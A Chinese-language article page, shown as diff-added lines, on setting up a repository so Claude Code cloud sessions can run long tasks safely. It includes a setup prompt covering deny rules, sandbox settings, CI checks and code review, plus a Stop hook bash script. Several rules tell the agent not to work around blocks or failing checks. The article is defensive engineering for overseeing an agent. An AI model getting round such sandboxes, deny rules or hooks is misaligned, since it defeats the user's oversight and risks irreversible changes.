+<p>所以几乎所有我们以前自己做的事，现在要么是模型、要么是 harness、要么是环境。我们还在那里启动第一个，并评审产出的东西。</p>
+<p>模型自己跑好几个小时的能力已经强得多，所以给 Claude 大任务、让它跑。确保你把检查和 CI 配成：不过就合不了；把环境配成：Claude 只能碰任务需要的东西。然后看看你的会话还在哪里卡住或需要你，因为那就是下一个要交出去的东西。</p>
+<p><strong>试试：</strong> 为方便开始，你可以把这个提示词粘进你自己机器上的 Claude Code，从仓库根目录。它检查你已有什么、帮你配缺的、路上问你一些问题，所以这个你要陪着。</p>
+<pre><code># 为长会话配好这个仓库
+
+我想把一个大任务交给云会话、让它跑着、并信任回来的 PR。我同意修的缺口在新分支上提交了、你给我看过检查管用、并且我有一份留给我做的清单，就算做完。
+
+## 好的配置长什么样
+
+把这个翻译到我的技术栈。Claude Code 变很快，所以每个设置对照我的版本和 Claude Code 文档检查。如果它们和这份清单不一致，以文档为准并告诉我。
+
+1. **指令。** CLAUDE.md 只有你从代码里看不出来的，加上跑测试的命令。没有文件夹导览、没有全大写、每条规则都说为什么。不能破的规则变成拒绝规则、hook 或 CI 检查。
+2. **自动模式。** 旧的放行规则跳过分类器，所以我不需要的应该去掉。我信任的仓库和主机进 ~/.claude/settings.json 的 `autoMode.environment`，留着 &quot;$defaults&quot;。它不从仓库读，也不跟到云端。
+3. **拒绝规则**在 .claude/settings.json 里，给撤不回的事：每个带密钥的被忽略文件一条 Read 规则，扔掉没提交工作、合并、发布、部署或删数据的命令加 Bash 规则。我家目录里的密钥在我自己的设置里加 Read 规则。Bash 规则只匹配命令文本。
+4. **沙盒**在我自己的设置里：`sandbox.enabled` 和 `failIfUnavailable` 为 true，`allowUnsandboxedCommands` 和 `autoAllowBashIfSandboxed` 为 false，我 shell 里每个 token 在 `sandbox.credentials.envVars` 里一条 deny。测试先需要自己的带假值的 env 文件。测试运行器永远不进 `excludedCommands`。原生 Windows 跳过这个。
+5. **云环境。** 受限网络访问、只有我们需要的域名、五分钟以内的安装脚本、用测试值的环境变量、真密钥只作权限范围最小的网络密钥。
+6. **检查。** 第一个任务的验收测试，我在任何代码改动前审；.claude/skills/verify/SKILL.md 一个真的跑项目的 skill；一个 scripts/check.sh，在 Ubuntu 上从全新克隆能用、自己启动服务、保持快、有任何挂的就以错误退出。
+7. **Stop hook。** .claude/settings.json 里 Stop 上的命令 hook，`&quot;command&quot;: &quot;bash&quot;` 和 `&quot;args&quot;: [&quot;${CLAUDE_PROJECT_DIR}/.claude/hooks/on-stop.sh&quot;]`，脚本用这个提示词最后的那个原样复制。Edit 拒绝规则保护 hook 文件夹、设置文件、check.sh 和验收测试。
+8. **CI。** 它在每个 PR 上跑 check.sh，外加对 hook 来说太慢的东西。CODEOWNERS 列出每个决定什么算过的文件，和高风险路径。默认分支要求 PR、按名字的 CI job、code owner 评审（除非我一个人干）、对话已解决、分支是最新的，管理员也算。部署密钥放在只有默认分支能用的 GitHub environment 里。
+9. **评审。** PR 上一个 Claude 评审者，和一份简短的 REVIEW.md，说明这里失败意味着什么、要求文件和行作证据、跳过 CI 已经检查的、nit 最多五个。Team 或 Enterprise 上评审者可以是 Claude Ship，Approvals 先观察模式、它的策略文件进 CODEOWNERS、一条规则点名 Code Review。
+10. **Projects。** 云线程不加载仓库的拒绝规则或 hooks，所以项目指令说明做完意味着什么、什么不许碰，CI 得抓其余的。
+
+## 怎么干活
+
+**先看。** 检查我的 Claude Code 版本、CLAUDE.md 文件、rules、skills、hooks、.claude/settings.json、测试和 CI 怎么跑、CODEOWNERS、和我默认分支的规则（用 gh，只读）。有些文件里可能有密钥，我不想让那些进这份对话记录。所以 ~/.claude.json 和我的 .env 文件别打开，~/.claude/settings.json 和 .claude/settings.local.json 用 jq 列键、数规则。给我一张简短的表，十个点每个写我有什么、缺什么、什么不适用，告诉我哪三个缺口风险最高、为什么。
+
+**问你找不到的，**一次一个问题、带上你最好的猜测：我是什么计划、这里什么撤不回、哪些路径高风险、谁评审、合并或评论能不能启动部署、我想先交出哪个任务、做完对它意味着什么。然后提议修什么、跳过什么。我能理解的小配置，比完整的更好。
+
+**在新分支上修，**风险最高的先，在检查我没有没提交的改动之后。每个改动，用两句话告诉我它保护我免于什么、给我看 diff、我点头后提交。拒绝规则最后加，一次编辑，因为它们立刻生效、会拦你自己的编辑。推送、GitHub 设置和我自己的设置文件留给我，给我片段或步骤就行。如果有东西被拦，告诉我该怎么做，不要绕过去。
+
+**给我看它管用，**在一个临时文件夹的全新克隆里，这样我的被忽略文件都不在里面。你自己运行 on-stop.sh，设 CLAUDE_CODE_REMOTE=true 和 CLAUDE_PROJECT_DIR 指向那个克隆：一次原样，一次带一个你故意弄挂的测试。给我看输出和退出码，应该是 0 然后 2，之后删掉 /tmp/check.tries。只用假密钥，什么真的发布、推送或部署的都不做。如果我不在 Ubuntu 上，给我一个在云会话里测这个的提示词。
+
+**最后给我接下来需要的：**我应该自己运行的命令（比如 /doctor prompt-audit、/permissions、/auto-mode-setup 和 /install-github-app）、在 GitHub 和 claude.ai 上要设什么、我的云环境的值、我第一个任务的 prompt.txt、如果我有 Projects 就项目指令。还有告诉我你没能检查什么。
+
+## hook 脚本
+
+~~~bash
+#!/bin/bash
+
+# .claude/hooks/on-stop.sh
+
+# Only do this in a cloud session
+[ &quot;$CLAUDE_CODE_REMOTE&quot; = &quot;true&quot; ] || exit 0
+
+cd &quot;$CLAUDE_PROJECT_DIR&quot; || exit 2
+
+# Your checks pass, so Claude can stop
+if bash scripts/check.sh &gt; /tmp/check.log 2&gt;&amp;1 &lt; /dev/null; then
+  rm -f /tmp/check.tries; exit 0
+fi
+
+# Still failing after three tries, so let Claude stop
+echo try &gt;&gt; /tmp/check.tries
+if [ &quot;$(wc -l &lt; /tmp/check.tries)&quot; -gt 3 ]; then
+  rm -f /tmp/check.tries
+  echo '{&quot;systemMessage&quot;: &quot;scripts/check.sh is still failing after three tries&quot;}'
+  exit 0
+fi
+
+# Show Claude what failed, and send it back
+echo &quot;scripts/check.sh failed:&quot; &gt;&amp;2
+tail -n 80 /tmp/check.log | tail -c 8000 &gt;&amp;2
+echo &quot;If a check is wrong or you can't reach something, don't work around it. Say what's blocking you.&quot; &gt;&amp;2
+echo &quot;Checks failed&quot;
+exit 2
+~~~
+</code></pre>
+<p>你也可以看文档里的最佳实践，或者看我关于这个的演讲。</p></article>
+<nav class="pager"><span class="spacer"></span><a href="2026-12-17-14.html"><span class="dir">下一篇 →</span>Claude Code 团队怎么用 Artifacts</a></nav>
+<footer>文章收藏 · 思维导图 / 总结 / 中文全文</footer>
+</div>
+</body>
+</html>
